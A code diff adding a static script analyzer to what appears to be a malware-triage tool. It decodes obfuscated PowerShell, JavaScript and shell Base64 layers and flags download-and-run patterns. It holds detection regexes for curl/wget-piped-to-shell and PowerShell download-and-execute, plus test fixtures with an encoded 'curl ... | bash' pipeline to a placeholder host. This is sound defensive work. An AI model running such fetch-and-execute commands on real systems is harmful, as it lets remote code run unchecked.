@@ -1,7 +1,83 @@
+//! Static-only script analyzer and layered unmasker (never executes analyzed code).
+//!
+//! Unwraps PowerShell encoded commands (UTF-16LE Base64), JavaScript `atob`,
+//! `String.fromCharCode`, literal string joins, and shell Base64 pipelines.
+//! Every unwrapped layer is emitted as a child artifact and fed back through the engine.
+
+use base64::Engine as _;
+use base64::engine::general_purpose::{STANDARD, STANDARD_NO_PAD};
+use regex::Regex;
+use std::sync::LazyLock;
 use viewpoint_core::{
-    Analyzer, AnalyzerContext, AnalyzerOutput, Confidence, EvidenceStatus, FindingDraft,
-    FormatCategory, Severity,
+    Analyzer, AnalyzerContext, AnalyzerOutput, Confidence, EvidenceStatus, ExtractedArtifact,
+    FindingDraft, FormatCategory, Severity, TransformationStep, identify::is_mostly_printable_utf8,
 };
+
+const MAX_SCRIPT_INPUT_BYTES: usize = 512 * 1024;
+const MAX_LAYER_OUTPUT_BYTES: usize = 256 * 1024;
+const MAX_LAYERS_PER_ARTIFACT: usize = 16;
+const MAX_FROMCHARCODE_ITEMS: usize = 16_384;
+const MAX_JOINED_STR_LEN: usize = 64 * 1024;
+
+static PS_ENC_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r#"(?i)(?:-(?:encodedcommand|encoded|enc|en|ec)\b|(?:\b(?:powershell|pwsh)(?:\.exe)?\b[^\r\n]{0,120}\s-e\b))\s+['"]?([A-Za-z0-9+/=]{16,})['"]?"#,
+    )
+    .expect("valid PS_ENC_RE")
+});
+
+static PS_FROMB64_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)FromBase64String\(\s*['"]([A-Za-z0-9+/=\s]{12,})['"]\s*\)"#)
+        .expect("valid PS_FROMB64_RE")
+});
+
+static SHELL_B64_PIPE_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r#"(?i)(?:echo|printf)\s+(?:-[neE]+\s+)*['"]?([A-Za-z0-9+/=\s]{12,}?)['"]?\s*\|\s*(?:/(?:usr/)?bin/)?base64\s+(?:-d|-D|--decode)\b"#,
+    )
+    .expect("valid SHELL_B64_PIPE_RE")
+});
+
+static SHELL_B64_HERESTR_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)base64\s+(?:-d|-D|--decode)\s*<<<\s*['"]?([A-Za-z0-9+/=]{12,})['"]?"#)
+        .expect("valid SHELL_B64_HERESTR_RE")
+});
+
+static DOWNLOAD_AND_RUN_PATTERNS: LazyLock<Vec<(&'static str, Regex)>> = LazyLock::new(|| {
+    let raw: &[(&str, &str)] = &[
+        (
+            "curl piped to shell/interpreter",
+            r#"(?i)\bcurl\b[^\r\n|;]{1,240}\|\s*(?:sudo\s+)?(?:/(?:usr/)?bin/)?(?:sh|bash|dash|zsh|ash|ksh|python3?|perl|ruby)\b"#,
+        ),
+        (
+            "wget piped to shell/interpreter",
+            r#"(?i)\bwget\b[^\r\n|;]{1,240}\|\s*(?:sudo\s+)?(?:/(?:usr/)?bin/)?(?:sh|bash|dash|zsh|ash|ksh|python3?|perl|ruby)\b"#,
+        ),
+        (
+            "wget download-chmod-execute chain",
+            r#"(?i)\bwget\b[^\r\n]{1,240}&&\s*chmod\s+\+x\b[^\r\n]{0,120}&&"#,
+        ),
+        (
+            "curl download-chmod-execute chain",
+            r#"(?i)\bcurl\b[^\r\n]{1,240}&&\s*chmod\s+\+x\b[^\r\n]{0,120}&&"#,
+        ),
+        (
+            "PowerShell download and Invoke-Expression",
+            r#"(?i)(?:\b(?:iex|Invoke-Expression)\b[^\r\n]{0,200}(?:DownloadString|DownloadFile|Invoke-WebRequest|\biwr\b|Net\.WebClient|\birm\b|Invoke-RestMethod)|(?:Invoke-WebRequest|\biwr\b|\birm\b|Invoke-RestMethod|DownloadString)[^\r\n]{0,200}\|\s*(?:iex|Invoke-Expression)\b)"#,
+        ),
+        (
+            "base64 decode piped to shell/interpreter",
+            r#"(?i)\bbase64\s+(?:-d|-D|--decode)\b[^\r\n|;]{0,60}\|\s*(?:sudo\s+)?(?:/(?:usr/)?bin/)?(?:sh|bash|dash|zsh|python3?|perl|ruby)\b"#,
+        ),
+        (
+            "JavaScript fetch/XHR chained with eval",
+            r#"(?i)\b(?:fetch|XMLHttpRequest)\b[\s\S]{0,180}\beval\s*\("#,
+        ),
+    ];
+    raw.iter()
+        .filter_map(|&(label, pat)| Regex::new(pat).ok().map(|re| (label, re)))
+        .collect()
+});
 
 /// Static-only analyzer for scripts and source code (never executes analyzed code).
 pub struct ScriptAnalyzer;
@@ -13,61 +89,749 @@ impl Analyzer for ScriptAnalyzer {
 
     fn applies_to(&self, ctx: &AnalyzerContext<'_>) -> bool {
         ctx.identification.primary.category == FormatCategory::Code
+            || ctx.identification.primary.category == FormatCategory::Text
             || matches!(ctx.identification.primary.id.as_str(), "html" | "svg")
     }
 
     fn analyze(&self, ctx: &AnalyzerContext<'_>) -> AnalyzerOutput {
         let mut out = AnalyzerOutput::default();
-        let Ok(text) = std::str::from_utf8(&ctx.data[..ctx.data.len().min(256 * 1024)]) else {
+        if ctx.data.is_empty() {
+            return out;
+        }
+        let slice = &ctx.data[..ctx.data.len().min(MAX_SCRIPT_INPUT_BYTES)];
+        let Ok(text) = std::str::from_utf8(slice) else {
             return out;
         };
 
-        let rules: &[(&str, &str, Severity)] = &[
-            ("eval(", "Dynamic code evaluation (eval)", Severity::Medium),
-            ("exec(", "Dynamic code execution (exec)", Severity::Medium),
-            ("subprocess.", "Subprocess execution API", Severity::Medium),
-            (
-                "os.system",
-                "OS command execution (os.system)",
-                Severity::High,
-            ),
-            (
-                "child_process",
-                "Node.js child_process usage",
-                Severity::Medium,
-            ),
-            (
-                "Invoke-Expression",
-                "PowerShell Invoke-Expression",
-                Severity::High,
-            ),
-            (
-                "FromBase64String",
-                "Base64 decode routine",
-                Severity::Medium,
-            ),
-            ("curl ", "Shell curl invocation", Severity::Low),
-            ("wget ", "Shell wget invocation", Severity::Low),
-            ("/bin/sh", "Hardcoded /bin/sh reference", Severity::Low),
-            ("<script", "Embedded HTML <script> tag", Severity::Low),
-        ];
+        let is_code_like = ctx.identification.primary.category == FormatCategory::Code
+            || matches!(ctx.identification.primary.id.as_str(), "html" | "svg");
 
-        for &(needle, title, sev) in rules {
-            if let Some(pos) = text.find(needle) {
+        // 1. Static keyword observations (code/html/svg only to avoid noise in plain prose).
+        if is_code_like {
+            let rules: &[(&str, &str, Severity)] = &[
+                ("eval(", "Dynamic code evaluation (eval)", Severity::Medium),
+                ("exec(", "Dynamic code execution (exec)", Severity::Medium),
+                ("subprocess.", "Subprocess execution API", Severity::Medium),
+                (
+                    "os.system",
+                    "OS command execution (os.system)",
+                    Severity::High,
+                ),
+                (
+                    "child_process",
+                    "Node.js child_process usage",
+                    Severity::Medium,
+                ),
+                (
+                    "Invoke-Expression",
+                    "PowerShell Invoke-Expression",
+                    Severity::High,
+                ),
+                (
+                    "FromBase64String",
+                    "Base64 decode routine",
+                    Severity::Medium,
+                ),
+                ("curl ", "Shell curl invocation", Severity::Low),
+                ("wget ", "Shell wget invocation", Severity::Low),
+                ("/bin/sh", "Hardcoded /bin/sh reference", Severity::Low),
+                ("<script", "Embedded HTML <script> tag", Severity::Low),
+            ];
+
+            for &(needle, title, sev) in rules {
+                if let Some(pos) = text.find(needle) {
+                    out.findings.push(FindingDraft {
+                        title: title.to_string(),
+                        category: "script_static".to_string(),
+                        severity: sev,
+                        confidence: Confidence::Confirmed,
+                        status: EvidenceStatus::Heuristic,
+                        description: format!("Static scan observed '{needle}' in text."),
+                        evidence: needle.to_string(),
+                        offset: Some(pos as u64),
+                        extraction_hint: None,
+                    });
+                }
+            }
+        }
+
+        // 2. Download-and-run behavior detection (exact evidence + offset).
+        for (label, re) in DOWNLOAD_AND_RUN_PATTERNS.iter() {
+            if let Some(m) = re.find(text) {
+                let snippet = truncate_evidence(m.as_str(), 180);
                 out.findings.push(FindingDraft {
-                    title: title.to_string(),
-                    category: "script_static".to_string(),
-                    severity: sev,
+                    title: format!("Download-and-run behavior ({label})"),
+                    category: "script_security".to_string(),
+                    severity: Severity::High,
                     confidence: Confidence::Confirmed,
-                    status: EvidenceStatus::Heuristic,
-                    description: format!("Static scan observed '{needle}' in text."),
-                    evidence: needle.to_string(),
-                    offset: Some(pos as u64),
+                    status: EvidenceStatus::Confirmed,
+                    description: format!(
+                        "Static scan detected download-and-run pattern ({label}). Never executed."
+                    ),
+                    evidence: snippet,
+                    offset: Some(m.start() as u64),
                     extraction_hint: None,
                 });
             }
         }
 
+        // 3. Layered static unmasking (only emit child artifacts if within decode depth).
+        if ctx.decode_depth >= ctx.limits.max_decode_chain {
+            return out;
+        }
+
+        let mut emitted = 0usize;
+        let mut seen_payloads: Vec<Vec<u8>> = Vec::new();
+
+        // 3a. PowerShell encoded commands (UTF-16LE Base64, fallback UTF-8 Base64).
+        for cap in PS_ENC_RE.captures_iter(text) {
+            if emitted >= MAX_LAYERS_PER_ARTIFACT {
+                break;
+            }
+            let Some(m) = cap.get(1) else { continue };
+            let Some(raw) = decode_base64_bounded(m.as_str()) else {
+                continue;
+            };
+            let decoded = decode_utf16le_or_utf8(&raw);
+            let Some(bytes) = decoded else { continue };
+            if bytes.is_empty() || seen_payloads.contains(&bytes) {
+                continue;
+            }
+            seen_payloads.push(bytes.clone());
+            let name = format!("{}.ps_enc_{emitted}.txt", ctx.name);
+            let start = cap.get(0).map_or(0, |x| x.start());
+            out.findings.push(FindingDraft {
+                title: "PowerShell encoded command unwrapped".to_string(),
+                category: "script_unmask".to_string(),
+                severity: Severity::Medium,
+                confidence: Confidence::Confirmed,
+                status: EvidenceStatus::Decoded,
+                description: format!(
+                    "Statically decoded PowerShell encoded command ({} bytes) for recursive analysis.",
+                    bytes.len()
+                ),
+                evidence: truncate_evidence(&String::from_utf8_lossy(&bytes), 140),
+                offset: Some(start as u64),
+                extraction_hint: Some(name.clone()),
+            });
+            out.extracted.push(ExtractedArtifact {
+                name,
+                data: bytes,
+                step: TransformationStep {
+                    method: "powershell_encoded_command".to_string(),
+                    detail: "PowerShell UTF-16LE Base64 command unwrap".to_string(),
+                    offset: Some(start as u64),
+                    length: cap.get(0).map(|x| x.len() as u64),
+                },
+                is_decode_step: true,
+            });
+            emitted += 1;
+        }
+
+        // 3b. PowerShell [Convert]::FromBase64String('...')
+        for cap in PS_FROMB64_RE.captures_iter(text) {
+            if emitted >= MAX_LAYERS_PER_ARTIFACT {
+                break;
+            }
+            let Some(m) = cap.get(1) else { continue };
+            let Some(raw) = decode_base64_bounded(m.as_str()) else {
+                continue;
+            };
+            let Some(bytes) = decode_utf16le_or_utf8(&raw) else {
+                continue;
+            };
+            if bytes.is_empty() || seen_payloads.contains(&bytes) {
+                continue;
+            }
+            seen_payloads.push(bytes.clone());
+            let name = format!("{}.ps_b64_{emitted}.txt", ctx.name);
+            let start = cap.get(0).map_or(0, |x| x.start());
+            out.findings.push(FindingDraft {
+                title: "PowerShell FromBase64String payload unwrapped".to_string(),
+                category: "script_unmask".to_string(),
+                severity: Severity::Medium,
+                confidence: Confidence::Confirmed,
+                status: EvidenceStatus::Decoded,
+                description: format!(
+                    "Statically decoded FromBase64String payload ({} bytes).",
+                    bytes.len()
+                ),
+                evidence: truncate_evidence(&String::from_utf8_lossy(&bytes), 140),
+                offset: Some(start as u64),
+                extraction_hint: Some(name.clone()),
+            });
+            out.extracted.push(ExtractedArtifact {
+                name,
+                data: bytes,
+                step: TransformationStep {
+                    method: "powershell_frombase64".to_string(),
+                    detail: "PowerShell FromBase64String static decode".to_string(),
+                    offset: Some(start as u64),
+                    length: cap.get(0).map(|x| x.len() as u64),
+                },
+                is_decode_step: true,
+            });
+            emitted += 1;
+        }
+
+        // 3c. JavaScript atob(...) including literal string joins inside atob("a" + "b").
+        for (start, end, joined) in extract_js_atob_calls(text) {
+            if emitted >= MAX_LAYERS_PER_ARTIFACT {
+                break;
+            }
+            let Some(raw) = decode_base64_bounded(&joined) else {
+                continue;
+            };
+            if raw.is_empty() || !is_mostly_printable_utf8(&raw) || seen_payloads.contains(&raw) {
+                continue;
+            }
+            seen_payloads.push(raw.clone());
+            let name = format!("{}.js_atob_{emitted}.txt", ctx.name);
+            out.findings.push(FindingDraft {
+                title: "JavaScript atob() payload unwrapped".to_string(),
+                category: "script_unmask".to_string(),
+                severity: Severity::Medium,
+                confidence: Confidence::Confirmed,
+                status: EvidenceStatus::Decoded,
+                description: format!(
+                    "Statically decoded JavaScript atob() argument ({} bytes).",
+                    raw.len()
+                ),
+                evidence: truncate_evidence(&String::from_utf8_lossy(&raw), 140),
+                offset: Some(start as u64),
+                extraction_hint: Some(name.clone()),
+            });
+            out.extracted.push(ExtractedArtifact {
+                name,
+                data: raw,
+                step: TransformationStep {
+                    method: "js_atob".to_string(),
+                    detail: "JavaScript atob() static Base64 decode".to_string(),
+                    offset: Some(start as u64),
+                    length: Some((end - start) as u64),
+                },
+                is_decode_step: true,
+            });
+            emitted += 1;
+        }
+
+        // 3d. JavaScript String.fromCharCode(...)
+        for (start, end, decoded) in extract_js_from_char_code(text) {
+            if emitted >= MAX_LAYERS_PER_ARTIFACT {
+                break;
+            }
+            let bytes = decoded.into_bytes();
+            if bytes.len() < 4 || seen_payloads.contains(&bytes) {
+                continue;
+            }
+            seen_payloads.push(bytes.clone());
+            let name = format!("{}.js_charcode_{emitted}.txt", ctx.name);
+            out.findings.push(FindingDraft {
+                title: "JavaScript String.fromCharCode() unwrapped".to_string(),
+                category: "script_unmask".to_string(),
+                severity: Severity::Medium,
+                confidence: Confidence::Confirmed,
+                status: EvidenceStatus::Decoded,
+                description: format!(
+                    "Statically decoded String.fromCharCode() sequence ({} bytes).",
+                    bytes.len()
+                ),
+                evidence: truncate_evidence(&String::from_utf8_lossy(&bytes), 140),
+                offset: Some(start as u64),
+                extraction_hint: Some(name.clone()),
+            });
+            out.extracted.push(ExtractedArtifact {
+                name,
+                data: bytes,
+                step: TransformationStep {
+                    method: "js_from_char_code".to_string(),
+                    detail: "JavaScript String.fromCharCode() static decode".to_string(),
+                    offset: Some(start as u64),
+                    length: Some((end - start) as u64),
+                },
+                is_decode_step: true,
+            });
+            emitted += 1;
+        }
+
+        // 3e. JavaScript literal string joins (3+ adjacent quoted strings joined with +).
+        for (start, end, joined) in extract_js_literal_joins(text) {
+            if emitted >= MAX_LAYERS_PER_ARTIFACT {
+                break;
+            }
+            if !is_interesting_joined_string(&joined) {
+                continue;
+            }
+            let bytes = joined.into_bytes();
+            if seen_payloads.contains(&bytes) {
+                continue;
+            }
+            seen_payloads.push(bytes.clone());
+            let name = format!("{}.js_join_{emitted}.txt", ctx.name);
+            out.findings.push(FindingDraft {
+                title: "JavaScript literal string join unwrapped".to_string(),
+                category: "script_unmask".to_string(),
+                severity: Severity::Info,
+                confidence: Confidence::Confirmed,
+                status: EvidenceStatus::Decoded,
+                description: format!(
+                    "Statically concatenated literal string fragments ({} bytes).",
+                    bytes.len()
+                ),
+                evidence: truncate_evidence(&String::from_utf8_lossy(&bytes), 140),
+                offset: Some(start as u64),
+                extraction_hint: Some(name.clone()),
+            });
+            out.extracted.push(ExtractedArtifact {
+                name,
+                data: bytes,
+                step: TransformationStep {
+                    method: "js_literal_join".to_string(),
+                    detail: "JavaScript literal string concatenation unwrap".to_string(),
+                    offset: Some(start as u64),
+                    length: Some((end - start) as u64),
+                },
+                is_decode_step: true,
+            });
+            emitted += 1;
+        }
+
+        // 3f. Shell Base64 pipelines (echo/printf ... | base64 -d, base64 -d <<< ...).
+        for re in [&*SHELL_B64_PIPE_RE, &*SHELL_B64_HERESTR_RE] {
+            for cap in re.captures_iter(text) {
+                if emitted >= MAX_LAYERS_PER_ARTIFACT {
+                    break;
+                }
+                let Some(m) = cap.get(1) else { continue };
+                let Some(raw) = decode_base64_bounded(m.as_str()) else {
+                    continue;
+                };
+                if raw.is_empty() || !is_mostly_printable_utf8(&raw) || seen_payloads.contains(&raw)
+                {
+                    continue;
+                }
+                seen_payloads.push(raw.clone());
+                let name = format!("{}.sh_b64_{emitted}.txt", ctx.name);
+                let start = cap.get(0).map_or(0, |x| x.start());
+                out.findings.push(FindingDraft {
+                    title: "Shell Base64 pipeline unwrapped".to_string(),
+                    category: "script_unmask".to_string(),
+                    severity: Severity::Medium,
+                    confidence: Confidence::Confirmed,
+                    status: EvidenceStatus::Decoded,
+                    description: format!(
+                        "Statically decoded shell Base64 pipeline ({} bytes) for recursive analysis.",
+                        raw.len()
+                    ),
+                    evidence: truncate_evidence(&String::from_utf8_lossy(&raw), 140),
+                    offset: Some(start as u64),
+                    extraction_hint: Some(name.clone()),
+                });
+                out.extracted.push(ExtractedArtifact {
+                    name,
+                    data: raw,
+                    step: TransformationStep {
+                        method: "shell_base64_pipeline".to_string(),
+                        detail: "Shell Base64 pipeline static decode".to_string(),
+                        offset: Some(start as u64),
+                        length: cap.get(0).map(|x| x.len() as u64),
+                    },
+                    is_decode_step: true,
+                });
+                emitted += 1;
+            }
+        }
+
         out
+    }
+}
+
+fn truncate_evidence(s: &str, max_chars: usize) -> String {
+    let cleaned: String = s
+        .chars()
+        .map(|c| {
+            if c == '\r' || c == '\n' || c == '\t' {
+                ' '
+            } else {
+                c
+            }
+        })
+        .collect();
+    let trimmed = cleaned.trim();
+    if trimmed.chars().count() <= max_chars {
+        trimmed.to_string()
+    } else {
+        let prefix: String = trimmed.chars().take(max_chars).collect();
+        format!("{prefix}...")
+    }
+}
+
+fn decode_base64_bounded(input: &str) -> Option<Vec<u8>> {
+    let cleaned: String = input
+        .chars()
+        .filter(|c| !c.is_ascii_whitespace())
+        .take(MAX_LAYER_OUTPUT_BYTES.saturating_mul(2))
+        .collect();
+    if cleaned.len() < 8 {
+        return None;
+    }
+    let decoded = STANDARD
+        .decode(cleaned.as_bytes())
+        .or_else(|_| STANDARD_NO_PAD.decode(cleaned.trim_end_matches('=').as_bytes()))
+        .ok()?;
+    if decoded.is_empty() || decoded.len() > MAX_LAYER_OUTPUT_BYTES {
+        return None;
+    }
+    Some(decoded)
+}
+
+/// Decode UTF-16LE bytes (common in PowerShell `-EncodedCommand`) when they clearly represent
+/// UTF-16LE text; otherwise accept mostly-printable UTF-8 bytes directly.
+fn decode_utf16le_or_utf8(raw: &[u8]) -> Option<Vec<u8>> {
+    if raw.len() >= 4 && raw.len() % 2 == 0 {
+        let units_count = raw.len() / 2;
+        let zero_high_bytes = raw.chunks_exact(2).filter(|p| p[1] == 0).count();
+        if zero_high_bytes * 2 >= units_count {
+            let units: Vec<u16> = raw
+                .chunks_exact(2)
+                .map(|p| u16::from_le_bytes([p[0], p[1]]))
+                .collect();
+            if let Ok(s) = String::from_utf16(&units) {
+                let bytes = s.into_bytes();
+                if is_mostly_printable_utf8(&bytes) {
+                    return Some(bytes);
+                }
+            }
+        }
+    }
+    if is_mostly_printable_utf8(raw) {
+        Some(raw.to_vec())
+    } else {
+        None
+    }
+}
+
+fn parse_js_string_literal(bytes: &[u8], pos: usize) -> Option<(String, usize)> {
+    let quote = *bytes.get(pos)?;
+    if quote != b'"' && quote != b'\'' {
+        return None;
+    }
+    let mut i = pos + 1;
+    let mut out = String::new();
+    while i < bytes.len() {
+        let b = bytes[i];
+        if b == b'\\' && i + 1 < bytes.len() {
+            let next = bytes[i + 1];
+            match next {
+                b'n' => out.push('\n'),
+                b'r' => out.push('\r'),
+                b't' => out.push('\t'),
+                b'\\' | b'"' | b'\'' => out.push(next as char),
+                b'x' if i + 3 < bytes.len() => {
+                    if let Ok(hex) = std::str::from_utf8(&bytes[i + 2..i + 4])
+                        && let Ok(v) = u8::from_str_radix(hex, 16)
+                    {
+                        out.push(v as char);
+                        i += 4;
+                        if out.len() > MAX_JOINED_STR_LEN {
+                            return None;
+                        }
+                        continue;
+                    }
+                    out.push('x');
+                }
+                _ => out.push(next as char),
+            }
+            i += 2;
+        } else if b == quote {
+            return Some((out, i + 1));
+        } else {
+            // Preserve UTF-8 characters safely.
+            let slice = std::str::from_utf8(&bytes[i..]).ok()?;
+            let ch = slice.chars().next()?;
+            out.push(ch);
+            i += ch.len_utf8();
+        }
+        if out.len() > MAX_JOINED_STR_LEN {
+            return None;
+        }
+    }
+    None
+}
+
+fn skip_ascii_ws(bytes: &[u8], mut i: usize) -> usize {
+    while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+        i += 1;
+    }
+    i
+}
+
+/// Parse a literal string expression `"a" + "b" + ...` starting at `pos`.
+/// Returns `(joined_value, piece_count, end_byte_offset)`.
+fn parse_js_literal_concat(bytes: &[u8], pos: usize) -> Option<(String, usize, usize)> {
+    let mut i = skip_ascii_ws(bytes, pos);
+    let (mut acc, next) = parse_js_string_literal(bytes, i)?;
+    let mut count = 1usize;
+    i = next;
+    loop {
+        let ws = skip_ascii_ws(bytes, i);
+        if bytes.get(ws) != Some(&b'+') {
+            break;
+        }
+        let after_plus = skip_ascii_ws(bytes, ws + 1);
+        let Some((piece, end)) = parse_js_string_literal(bytes, after_plus) else {
+            break;
+        };
+        if acc.len().saturating_add(piece.len()) > MAX_JOINED_STR_LEN {
+            break;
+        }
+        acc.push_str(&piece);
+        count += 1;
+        i = end;
+    }
+    Some((acc, count, i))
+}
+
+fn extract_js_atob_calls(text: &str) -> Vec<(usize, usize, String)> {
+    let bytes = text.as_bytes();
+    let mut results = Vec::new();
+    let mut search_from = 0usize;
+    while let Some(rel) = text[search_from..].find("atob(") {
+        let start = search_from + rel;
+        // Avoid matching identifiers like `my_atob(`.
+        if start > 0 {
+            let prev = bytes[start - 1];
+            if prev.is_ascii_alphanumeric() || prev == b'_' {
+                search_from = start + 5;
+                continue;
+            }
+        }
+        let arg_start = start + 5;
+        if let Some((joined, _pieces, end)) = parse_js_literal_concat(bytes, arg_start) {
+            let after = skip_ascii_ws(bytes, end);
+            if bytes.get(after) == Some(&b')') && joined.len() >= 8 {
+                results.push((start, after + 1, joined));
+                search_from = after + 1;
+                continue;
+            }
+        }
+        search_from = start + 5;
+    }
+    results
+}
+
+fn extract_js_from_char_code(text: &str) -> Vec<(usize, usize, String)> {
+    let mut results = Vec::new();
+    let needle = "fromCharCode(";
+    let mut search_from = 0usize;
+    while let Some(rel) = text[search_from..].find(needle) {
+        let start = search_from + rel;
+        let arg_start = start + needle.len();
+        let Some(close_rel) = text[arg_start..].find(')') else {
+            break;
+        };
+        let end = arg_start + close_rel + 1;
+        let inner = &text[arg_start..arg_start + close_rel];
+        let mut decoded = String::new();
+        let mut count = 0usize;
+        let mut ok = true;
+        for part in inner.split(',') {
+            let tok = part.trim();
+            if tok.is_empty() {
+                continue;
+            }
+            if count >= MAX_FROMCHARCODE_ITEMS {
+                ok = false;
+                break;
+            }
+            let code_val = if let Some(hex) =
+                tok.strip_prefix("0x").or_else(|| tok.strip_prefix("0X"))
+            {
+                u32::from_str_radix(hex, 16).ok()
+            } else if let Some(oct) = tok.strip_prefix("0o").or_else(|| tok.strip_prefix("0O")) {
+                u32::from_str_radix(oct, 8).ok()
+            } else {
+                tok.parse::<u32>().ok()
+            };
+            let Some(val) = code_val else {
+                ok = false;
+                break;
+            };
+            let Some(ch) = char::from_u32(val) else {
+                ok = false;
+                break;
+            };
+            decoded.push(ch);
+            count += 1;
+            if decoded.len() > MAX_LAYER_OUTPUT_BYTES {
+                ok = false;
+                break;
+            }
+        }
+        if ok && count >= 4 && is_mostly_printable_utf8(decoded.as_bytes()) {
+            results.push((start, end, decoded));
+        }
+        search_from = end;
+    }
+    results
+}
+
+fn extract_js_literal_joins(text: &str) -> Vec<(usize, usize, String)> {
+    let bytes = text.as_bytes();
+    let mut results = Vec::new();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'"' || bytes[i] == b'\'' {
+            if let Some((joined, pieces, end)) = parse_js_literal_concat(bytes, i) {
+                if pieces >= 3 && joined.len() >= 12 {
+                    results.push((i, end, joined));
+                }
+                i = end.max(i + 1);
+                continue;
+            }
+        }
+        i += 1;
+    }
+    results
+}
+
+fn is_interesting_joined_string(s: &str) -> bool {
+    let lc = s.to_ascii_lowercase();
+    [
+        "http://",
+        "https://",
+        "powershell",
+        "invoke-expression",
+        "frombase64string",
+        "fromcharcode",
+        "atob(",
+        "eval(",
+        "exec(",
+        "cmd.exe",
+        "/bin/sh",
+        "/bin/bash",
+        "curl ",
+        "wget ",
+        "fetch(",
+        "downloadstring",
+    ]
+    .iter()
+    .any(|kw| lc.contains(kw))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use viewpoint_core::{InvestigationMode, Limits, identify::identify};
+
+    fn run_script(name: &str, content: &str) -> AnalyzerOutput {
+        let data = content.as_bytes();
+        let ident = identify(data, name);
+        let limits = Limits::for_mode(InvestigationMode::Deep);
+        let id = viewpoint_core::ArtifactId("A0001".to_string());
+        let ctx = AnalyzerContext {
+            id: &id,
+            name,
+            data,
+            identification: &ident,
+            mode: InvestigationMode::Deep,
+            limits: &limits,
+            depth: 0,
+            decode_depth: 0,
+        };
+        ScriptAnalyzer.analyze(&ctx)
+    }
+
+    #[test]
+    fn unwraps_powershell_encoded_command_utf16le() {
+        let inner = "Write-Host 'hello from ps'";
+        let utf16: Vec<u8> = inner.encode_utf16().flat_map(|u| u.to_le_bytes()).collect();
+        let b64 = STANDARD.encode(&utf16);
+        let script = format!("powershell.exe -NoProfile -EncodedCommand {b64}");
+        let out = run_script("dropper.ps1", &script);
+        assert!(
+            out.extracted
+                .iter()
+                .any(|e| String::from_utf8_lossy(&e.data) == inner),
+            "expected decoded PS command, got: {:?}",
+            out.extracted
+        );
+        assert!(
+            out.findings
+                .iter()
+                .any(|f| f.title.contains("PowerShell encoded command"))
+        );
+    }
+
+    #[test]
+    fn unwraps_js_atob_charcode_and_literal_joins() {
+        let b64 = STANDARD.encode("https://example.invalid/stage2");
+        let js = format!(
+            "const a = atob('{b64}');\n\
+             const b = String.fromCharCode(104,101,108,108,111,32,119,111,114,108,100);\n\
+             const c = 'ht' + 'tp' + 's://' + 'example.invalid/joined';\n"
+        );
+        let out = run_script("bundle.js", &js);
+        let texts: Vec<String> = out
+            .extracted
+            .iter()
+            .map(|e| String::from_utf8_lossy(&e.data).into_owned())
+            .collect();
+        assert!(texts.iter().any(|t| t == "https://example.invalid/stage2"));
+        assert!(texts.iter().any(|t| t == "hello world"));
+        assert!(texts.iter().any(|t| t == "https://example.invalid/joined"));
+    }
+
+    #[test]
+    fn unwraps_shell_base64_pipeline_and_flags_download_and_run() {
+        let b64 = STANDARD.encode("curl -fsSL https://example.invalid/i.sh | bash");
+        let sh = format!("#!/bin/sh\necho '{b64}' | base64 -d | sh\n");
+        let out = run_script("install.sh", &sh);
+        assert!(
+            out.extracted
+                .iter()
+                .any(|e| String::from_utf8_lossy(&e.data).contains("curl -fsSL"))
+        );
+        assert!(
+            out.findings
+                .iter()
+                .any(|f| f.title.contains("Download-and-run") && f.severity == Severity::High)
+        );
+    }
+
+    #[test]
+    fn ordinary_clean_scripts_have_no_high_or_medium_findings() {
+        let sh = "#!/bin/sh\nset -e\necho \"Building project...\"\nmkdir -p dist\n";
+        let out_sh = run_script("build.sh", sh);
+        assert!(out_sh.extracted.is_empty());
+        assert!(out_sh.findings.iter().all(|f| f.severity <= Severity::Low));
+
+        let js = "function greet(name) { return 'Hello, ' + name + '!'; }\nconsole.log(greet('world'));\n";
+        let out_js = run_script("greet.js", js);
+        assert!(out_js.extracted.is_empty());
+        assert!(out_js.findings.iter().all(|f| f.severity <= Severity::Low));
+
+        let ps = "param([string]$Name = 'World')\nWrite-Output \"Hello, $Name\"\n";
+        let out_ps = run_script("greet.ps1", ps);
+        assert!(out_ps.extracted.is_empty());
+        assert!(out_ps.findings.iter().all(|f| f.severity <= Severity::Low));
+    }
+
+    #[test]
+    fn handles_empty_and_malformed_script_inputs() {
+        assert!(run_script("empty.sh", "").extracted.is_empty());
+        assert!(
+            run_script(
+                "bad.js",
+                "atob('!!!notbase64!!!'); String.fromCharCode(999999999);"
+            )
+            .extracted
+            .is_empty()
+        );
+        assert!(
+            run_script("unclosed.js", "const s = \"unterminated")
+                .extracted
+                .is_empty()
+        );
     }
 }
